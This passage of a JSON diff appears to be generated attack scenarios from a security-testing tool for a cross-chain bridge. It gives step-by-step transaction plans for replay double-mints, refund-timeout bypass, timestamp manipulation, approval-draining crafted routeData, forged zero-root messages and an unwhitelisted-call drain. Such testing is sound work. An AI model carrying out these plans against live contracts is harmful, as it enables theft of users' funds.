+     "step": 2,
+     "chain": "relay",
+     "action": "faithful",
+     "params": {},
+     "description": "Relay message to destination"
+    },
+    {
+     "step": 3,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "proveAndProcess",
+     "params": {},
+     "description": "First process on destination (legitimate)"
+    },
+    {
+     "step": 4,
+     "chain": "relay",
+     "action": "replay",
+     "params": {
+      "replay_index": "0"
+     },
+     "description": "Replay same relay message"
+    },
+    {
+     "step": 5,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "proveAndProcess",
+     "params": {},
+     "description": "Process replayed message (double mint)"
+    }
+   ],
+   "retrieved_exploits": [
+    "ronin_20220323",
+    "multichain_20230715",
+    "polynetwork_20210810"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "sourceRouter.totalLocked() >= 208000000000000000000000",
+     "description": "Legitimate deposit on source chain"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "relay.message_count > 0",
+     "description": "Relay message to destination"
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "replica.processedMessages(messageHash) == true",
+     "description": "First process on destination (legitimate)"
+    },
+    {
+     "waypoint_id": "w4",
+     "after_step": 4,
+     "predicate": "relay.message_count > sourceRouter.deposits_count",
+     "description": "Replay same relay message"
+    },
+    {
+     "waypoint_id": "w5",
+     "after_step": 5,
+     "predicate": "replica.processedMessages(messageHash) == true",
+     "description": "Process replayed message (double mint)"
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_timeliness_zero_timeout_refund",
+   "target_invariant": "timeliness_refund_after_timeout",
+   "vulnerability_class": "Improper Input Validation",
+   "confidence": 0.9,
+   "description": "An attacker bypasses the refund timeout by supplying a timeout value of zero within the `routeData` of a deposit transaction. This allows them to claim an immediate refund before the cross-chain message can be processed, creating a race condition that could be exploited for a double spend. The vulnerability lies in the contract's failure to enforce a minimum timeout value on user-supplied parameters.",
+   "actions": [
+    {
+     "action_id": "act_1_deposit",
+     "action_type": "evm_transaction",
+     "chain": "source",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "parameters": {
+      "routeId": 1,
+      "fromToken": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+      "toToken": "0x7ceB23fD6bC0add59E62ac25578270cFf1b9f619",
+      "amount": "10000000000000000000",
+      "fromUser": "ATTACKER_EOA",
+      "recipient": "ATTACKER_EOA_DEST",
+      "routeData": "0x0000000000000000000000000000000000000000000000000000000000000000"
+     },
+     "description": "Attacker calls `performAction` to bridge 10 WETH. The `routeData` is crafted to encode a timeout value of 0, which the contract's route implementation is assumed to parse and store.",
+     "waypoints": [
+      {
+       "type": "onchain_state",
+       "chain": "source",
+       "predicate": "SocketGateway.lockedFunds(TX_ID).amount == 10e18",
+       "description": "10 WETH are locked in the SocketGateway contract."
+      },
+      {
+       "type": "onchain_state",
+       "chain": "source",
+       "predicate": "SocketGateway.getDepositDetails(TX_ID).timeout == 0",
+       "description": "The deposit is registered with a timeout of 0, read from the malicious `routeData`."
+      }
+     ],
+     "step": 1,
+     "params": {
+      "routeId": 1,
+      "fromToken": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+      "toToken": "0x7ceB23fD6bC0add59E62ac25578270cFf1b9f619",
+      "amount": "10000000000000000000",
+      "fromUser": "ATTACKER_EOA",
+      "recipient": "ATTACKER_EOA_DEST",
+      "routeData": "0x0000000000000000000000000000000000000000000000000000000000000000"
+     }
+    },
+    {
+     "action_id": "act_2_refund",
+     "action_type": "evm_transaction",
+     "chain": "source",
+     "contract": "SocketGateway",
+     "function": "claimRefund",
+     "parameters": {
+      "transactionId": "TX_ID_FROM_ACT_1"
+     },
+     "description": "In a subsequent transaction within the same or next block, the attacker calls `claimRefund`. The timeout check `require(block.timestamp > depositTimestamp + 0)` passes immediately, releasing the funds.",
+     "waypoints": [
+      {
+       "type": "onchain_state",
+       "chain": "source",
+       "predicate": "WETH.balanceOf(ATTACKER_EOA) >= initial_balance - gas_cost",
+       "description": "Attacker's WETH balance is restored, proving the refund was successful before the timeout period elapsed."
+      },
+      {
+       "type": "invariant_violation",
+       "chain": "source",
+       "predicate": "block.timestamp < depositTimestamp(TX_ID) + MINIMUM_SYSTEM_TIMEOUT",
+       "description": "The refund was processed even though the actual, reasonable timeout period had not passed, violating the timeliness invariant."
+      }
+     ],
+     "step": 2,
+     "params": {
+      "transactionId": "TX_ID_FROM_ACT_1"
+     }
+    }
+   ],
+   "retrieved_exploits": [
+    "ronin_20220323",
+    "polynetwork_20210810",
+    "multichain_20230715"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker calls `performAction` to bridge 10 WETH. The `routeData` is crafted to encode a timeout value of 0, which the contract's route implementation is assumed to parse and store."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "In a subsequent transaction within the same or next block, the attacker calls `claimRefund`. The timeout check `require(block.timestamp > depositTimestamp + 0)` passes immediately, releasing the funds."
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_timeout_bypass_miner_collusion_01",
+   "target_invariant": "timeliness_execution_before_timeout",
+   "vulnerability_class": "Timestamp_Manipulation",
+   "confidence": 0.6,
+   "retrieved_exploits": [
+    "polynetwork_20210810",
+    "multichain_20230215",
+    "nomad_20220801"
+   ],
+   "actions": [
+    {
+     "chain": "source",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "params": {
+      "routeId": 1,
+      "fromUser": "0xUSER000000000000000000000000000000000001",
+      "fromToken": "0xSRC_TOKEN_ADDR00000000000000000000000000",
+      "amount": "1000000000",
+      "recipient": "0xUSER000000000000000000000000000000000001",
+      "toToken": "0xDST_TOKEN_ADDR00000000000000000000000000",
+      "actionData": "0x"
+     },
+     "description": "A user initiates a cross-chain transfer, locking 1000 tokens. A message is generated with a timestamp, `message.timestamp`.",
+     "waypoint": {
+      "predicate": "source.SocketGateway.totalLocked(fromToken) >= 1000000000"
+     },
+     "step": 1
+    },
+    {
+     "chain": "relay",
+     "action": "delay_message",
+     "mode": "delayed",
+     "params": {
+      "message_hash": "0xMESSAGE_HASH_FROM_STEP_1",
+      "delay_duration_seconds": 3600
+     },
+     "description": "A malicious relayer observes the message but withholds it, waiting for a period longer than the protocol's `TIMEOUT_PERIOD`.",
+     "waypoint": {
+      "predicate": "current_wall_clock_time > message.timestamp + TIMEOUT_PERIOD"
+     },
+     "step": 2
+    },
+    {
+     "chain": "destination",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "params": {
+      "routeId": 1,
+      "fromUser": "0xUSER000000000000000000000000000000000001",
+      "fromToken": "0xSRC_TOKEN_ADDR00000000000000000000000000",
+      "amount": "1000000000",
+      "recipient": "0xUSER000000000000000000000000000000000001",
+      "toToken": "0xDST_TOKEN_ADDR00000000000000000000000000",
+      "actionData": "0x"
+     },
+     "tx_context": {
+      "block_timestamp": "message.timestamp + TIMEOUT_PERIOD - 1"
+     },
+     "description": "The relayer, colluding with or acting as a block producer, submits the expired message in a block with a manipulated timestamp that is just within the valid timeout window, causing the check to pass.",
+     "waypoint": {
+      "predicate": "destination.Recipient.balanceOf(toToken) >= 1000000000"
+     },
+     "step": 3
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "A user initiates a cross-chain transfer, locking 1000 tokens. A message is generated with a timestamp, `message.timestamp`."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "relay.message_count > 0",
+     "description": "A malicious relayer observes the message but withholds it, waiting for a period longer than the protocol's `TIMEOUT_PERIOD`."
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "step_3_executed",
+     "description": "The relayer, colluding with or acting as a block producer, submits the expired message in a block with a manipulated timestamp that is just within the valid timeout window, causing the check to pass."
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_route_hijack_skips_timestamp",
+   "target_invariant": "timeliness_deposit_timestamp_recorded",
+   "vulnerability_class": "logic_bug",
+   "confidence": 0.95,
+   "retrieved_exploits": [
+    "socket_20240116"
+   ],
+   "actions": [
+    {
+     "action_id": 1,
+     "chain": "source",
+     "actor": "TokenOwner",
+     "contract": "MockToken",
+     "function": "approve",
+     "params": {
+      "spender": "SocketGateway",
+      "amount": "1000000000000000000"
+     },
+     "description": "A user (TokenOwner) approves the SocketGateway contract to spend their tokens in preparation for a future cross-chain transfer.",
+     "waypoints": [
+      {
+       "predicate": "MockToken.allowance(TokenOwner, SocketGateway) >= 1000000000000000000",
+       "description": "The SocketGateway contract now has a sufficient allowance to transfer the TokenOwner's funds."
+      }
+     ],
+     "step": 1
+    },
+    {
+     "action_id": 2,
+     "chain": "source",
+     "actor": "ExternalCaller",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "params": {
+      "routeId": 1,
+      "fromUser": "TokenOwner",
+      "fromToken": "MockToken",
+      "amount": "1000000000000000000",
+      "recipient": "ExternalCaller",
+      "toToken": "MockToken",
+      "routeData": "0x<ENCODED_CALL_TO_TRANSFERFROM>"
+     },
+     "description": "Attacker calls performAction targeting the victim's funds. They use a routeId that points to a flawed implementation which allows arbitrary calls. The routeData is a crafted payload that executes `transferFrom(TokenOwner, ExternalCaller, amount)` using the SocketGateway's approval.",
+     "waypoints": [
+      {
+       "predicate": "MockToken.balanceOf(TokenOwner) == 0",
+       "description": "The victim's token balance has been drained."
+      },
+      {
+       "predicate": "MockToken.balanceOf(ExternalCaller) > 0",
+       "description": "The attacker has received the victim's tokens."
+      },
+      {
+       "predicate": "SocketGateway.depositTimestamps[<nonce_from_event>] == 0",
+       "description": "The funds were moved via performAction, but the control flow bypassed the logic for recording a deposit timestamp, violating the timeliness invariant and disabling refund capabilities."
+      }
+     ],
+     "step": 2
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "A user (TokenOwner) approves the SocketGateway contract to spend their tokens in preparation for a future cross-chain transfer."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker calls performAction targeting the victim's funds. They use a routeId that points to a flawed implementation which allows arbitrary calls. The routeData is a crafted payload that executes `transferFrom(TokenOwner, ExternalCaller, amount)` using the SocketGateway's approval."
+    }
+   ]
+  },
+  {
+   "scenario_id": "s17_fake_deposit_socket",
+   "target_invariant": "asset_conservation_no_ether_leak",
+   "vulnerability_class": "fake_deposit",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "process",
+     "params": {
+      "message": "0x0000000000000000000000000000000000000000000000000000000000000000"
+     },
+     "description": "Submit forged message with zero merkle root (Nomad-style bypass)"
+    },
+    {
+     "step": 2,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "handle",
+     "params": {
+      "amount": "26666000000000000000000",
+      "recipient": "0x000000000000000000000000000000000000dEaD"
+     },
+     "description": "Mint tokens against forged proof without legitimate source deposit"
+    }
+   ],
+   "retrieved_exploits": [
+    "qubit_20220127",
+    "nomad_20220801",
+    "polynetwork_20210810"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "replica.zero_root_accepted == true",
+     "description": "Submit forged message with zero merkle root (Nomad-style bypass)"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "destRouter.totalMinted() >= 26666000000000000000000",
+     "description": "Mint tokens against forged proof without legitimate source deposit"
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_unwhitelisted_call_drain",
+   "target_invariant": "authorization_external_call_whitelisted",
+   "vulnerability_class": "missing_input_validation",
+   "confidence": 0.9,
+   "description": "An attacker initiates a cross-chain transaction through a specific route that allows for external calls. Due to a missing whitelist check in this particular route's implementation, the attacker provides `routeData` that specifies a call to a malicious, attacker-controlled contract. After the bridge swaps the user's funds on the destination chain, it executes the external call. The malicious contract then approves the swapped funds for the attacker's EOA, allowing the attacker to drain the funds from the bridge contract.",
+   "retrieved_exploits": [
+    "socket_20221124"
+   ],
+   "actions": [
+    {
+     "action_id": "A100",
+     "action_type": "contract_deployment",
+     "chain": "destination",
+     "contract": "AttackerContract",
+     "function": "constructor",
+     "parameters": {},
+     "description": "Attacker deploys a contract with a function `maliciousApprove(address token, address spender, uint256 amount)` that calls `token.approve(spender, amount)`.",
+     "waypoint": {
+      "description": "Attacker's malicious contract is deployed on the destination chain.",
+      "predicate": "destination.contract_exists(AttackerContract.address)"
+     },
+     "step": 1,
+     "params": {}
+    },
+    {
+     "action_id": "A200",
+     "action_type": "contract_interaction",
+     "chain": "source",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "parameters": {
+      "routeId": "VULNERABLE_SWAP_AND_CALL_ROUTE_ID",
+      "fromToken": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "amount": "1000000000000",
+      "recipient": "AttackerContract.address",
+      "routeData": "calldata_encoding_call_to_attacker_contract"
+     },
+     "description": "Attacker calls `performAction` with crafted `routeData` targeting the malicious contract. The data instructs the contract to approve the swapped funds (e.g., WETH) for the attacker's EOA.",
+     "waypoint": {
+      "description": "The source chain bridge contract emits an event signaling the start of the cross-chain action.",
+      "predicate": "source.SocketGateway.event_emitted('ActionStarted')"
+     },
+     "step": 2,
+     "params": {
+      "routeId": "VULNERABLE_SWAP_AND_CALL_ROUTE_ID",
+      "fromToken": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "amount": "1000000000000",
+      "recipient": "AttackerContract.address",
+      "routeData": "calldata_encoding_call_to_attacker_contract"
+     }
+    },
+    {
+     "action_id": "A300",
+     "action_type": "relay_action",
+     "chain": "relay",
+     "mode": "faithful",
+     "description": "A relayer faithfully processes the source chain event and submits the transaction containing the malicious `routeData` to the destination chain.",
+     "waypoint": {
+      "description": "The relay transaction is present in the destination chain's mempool.",
+      "predicate": "destination.mempool_contains_tx_to('SocketGateway')"
+     },
+     "step": 3,
+     "params": {}
+    },
+    {
+     "action_id": "A400",
+     "action_type": "contract_interaction",
+     "chain": "destination",
+     "contract": "SocketGateway",
+     "function": "execute",
+     "parameters": {
+      "signedMessage": "signed_message_from_relay"
+     },
+     "description": "The destination bridge contract executes the route. It swaps funds and, due to the missing check, calls the attacker's contract, which executes `WETH.approve(ATTACKER_EOA, amount)`.",
+     "waypoint": {
+      "description": "The WETH token contract now has an allowance for the attacker to spend funds held by the SocketGateway.",
+      "predicate": "destination.WETH.allowance(SocketGateway.address, ATTACKER_EOA) > 0"
+     },
+     "step": 4,
+     "params": {
+      "signedMessage": "signed_message_from_relay"
+     }
+    },
+    {
+     "action_id": "A500",
+     "action_type": "contract_interaction",
+     "chain": "destination",
+     "contract": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+     "function": "transferFrom",
+     "parameters": {
+      "from": "SocketGateway.address",
+      "to": "ATTACKER_EOA",
+      "amount": "swapped_weth_amount"
+     },
+     "description": "Attacker calls `transferFrom` on the WETH contract to drain the approved funds from the Socket bridge contract.",
+     "waypoint": {
+      "description": "The attacker's WETH balance has increased by the amount drained from the bridge.",
+      "predicate": "destination.WETH.balanceOf(ATTACKER_EOA) > initial_balance"
+     },
+     "step": 5,
+     "params": {
+      "from": "SocketGateway.address",
+      "to": "ATTACKER_EOA",
+      "amount": "swapped_weth_amount"
+     }
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker deploys a contract with a function `maliciousApprove(address token, address spender, uint256 amount)` that calls `token.approve(spender, amount)`."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker calls `performAction` with crafted `routeData` targeting the malicious contract. The data instructs the contract to approve the swapped funds (e.g., WETH) for the attacker's EOA."
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "relay.message_count > 0",
+     "description": "A relayer faithfully processes the source chain event and submits the transaction containing the malicious `routeData` to the destination chain."
+    },
+    {
+     "waypoint_id": "w4",
+     "after_step": 4,
+     "predicate": "step_4_executed",
+     "description": "The destination bridge contract executes the route. It swaps funds and, due to the missing check, calls the attacker's contract, which executes `WETH.approve(ATTACKER_EOA, amount)`."
+    },
+    {
+     "waypoint_id": "w5",
+     "after_step": 5,
+     "predicate": "step_5_executed",
+     "description": "Attacker calls `transferFrom` on the WETH contract to drain the approved funds from the Socket bridge contract."
+    }
+   ]
+  }
+ ]
+}
